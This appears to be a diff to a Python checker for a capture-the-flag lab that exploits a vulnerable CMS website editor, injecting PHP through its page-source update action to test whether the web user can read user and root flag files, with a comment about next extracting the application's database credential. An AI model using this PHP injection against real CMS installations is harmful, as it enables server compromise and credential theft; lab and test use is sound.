@@ -13,6 +13,9 @@ from urllib.parse import urlencode, urljoin
 from urllib.request import HTTPCookieProcessor, Request, build_opener
 
 BASE = os.environ.get("BOARDLIGHT_BASE", "http://crm.boardlight.trytopwn.test:18080").rstrip("/") + "/"
+STAGE = os.environ.get("BOARDLIGHT_STAGE", "full").lower()
+if STAGE not in {"web", "full"}:
+    raise SystemExit("BOARDLIGHT_STAGE must be web or full")
 opener = build_opener(HTTPCookieProcessor(CookieJar()))
 
 
@@ -146,6 +149,20 @@ rendered = get(f"public/website/index.php?website={ref}&pageid={page_id}")
 expected = open("labs/boardlight/flags/web.txt", encoding="utf-8").read().strip()
 assert expected in rendered, "Native PHP page did not execute under Web file permissions"
 print("PASS: Genuine vulnerable PHP editor produced exact Web Flag over HTTP")
+token = csrf(edit)
+post("website/index.php", {
+    "token": token,
+    "action": "updatesource",
+    "website": ref,
+    "pageid": page_id,
+    "PAGE_CONTENT": '<?PHP echo (is_readable("/home/larissa/user.txt") ? "USER_READABLE" : "USER_DENIED")."|".(is_readable("/root/root.txt") ? "ROOT_READABLE" : "ROOT_DENIED"); ?>',
+})
+permissions_page = get(f"public/website/index.php?website={ref}&pageid={page_id}")
+assert "USER_DENIED|ROOT_DENIED" in permissions_page, "www-data unexpectedly reads a later-stage Flag"
+print("PASS: www-data cannot read the larissa User Flag or Root Flag")
+if STAGE == "web":
+    print("PASS: Web-only Challenge stopped after the www-data Web Flag; no application credentials were extracted")
+    raise SystemExit(0)
 
 # Continue the same real Web foothold: disclose the application's own
 # database credential through the vulnerable CMS page, not docker exec.
